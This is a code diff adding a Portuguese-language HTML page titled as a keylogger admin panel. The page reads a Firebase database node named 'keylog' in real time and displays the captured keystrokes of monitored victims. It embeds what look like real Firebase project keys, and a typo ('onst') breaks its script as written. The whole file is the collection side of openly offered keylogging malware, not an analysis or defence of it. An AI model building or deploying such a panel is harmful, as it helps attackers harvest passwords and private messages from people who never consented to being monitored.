@@ -1,0 +1,51 @@
+<!DOCTYPE html>
+<html lang="pt-br">
+<head>
+    <meta charset="UTF-8">
+    <title>Painel Admin - Keylogger</title>
+    <style>
+        body { font-family: monospace; background: #1e1e1e; color: #0f0; padding: 20px; }
+        .log-entry { border-bottom: 1px solid #333; padding: 10px; margin-bottom: 5px; word-break: break-all; }
+        h2 { color: #fff; }
+    </style>
+</head>
+<body>
+    <h2>📡 PAINEL DE DADOS AO VIVO</h2>
+    <div id="logs"></div>
+
+    <!-- Importando Firebase (Gratuito) -->
+    <script src="https://www.gstatic.com/firebasejs/9.6.1/firebase-app-compat.js"></script>
+    <script src="https://www.gstatic.com/firebasejs/9.6.1/firebase-database-compat.js"></script>
+
+    <script>
+        // --- CONFIGURAÇÃO DO FIREBASE (GRÁTIS) ---
+        // Crie um projeto gratuito em firebase.google.com e cole suas chaves aqui:
+        onst firebaseConfig = {
+  apiKey: "AIzaSyCD5FlHfIr3GfbDHDIO9A-rTrW1HP3BoSo",
+  authDomain: "meupainel-4e0ba.firebaseapp.com",
+  databaseURL: "https://meupainel-4e0ba-default-rtdb.firebaseio.com",
+  projectId: "meupainel-4e0ba",
+  storageBucket: "meupainel-4e0ba.firebasestorage.app",
+  messagingSenderId: "565776632578",
+  appId: "1:565776632578:web:e8e498fe50ea9fd57f901b"
+};
+
+        firebase.initializeApp(firebaseConfig);
+        const db = firebase.database();
+
+        // Ouvindo mudanças em tempo real
+        const logsDiv = document.getElementById('logs');
+        
+        db.ref('keylog').on('child_added', (snapshot) => {
+            const data = snapshot.val();
+            const time = new Date().toLocaleTimeString();
+            
+            const div = document.createElement('div');
+            div.className = 'log-entry';
+            div.innerHTML = `<strong>[${time}]</strong> ${data}<br>`;
+            
+            logsDiv.prepend(div); // Adiciona no topo
+        });
+    </script>
+</body>
+</html>
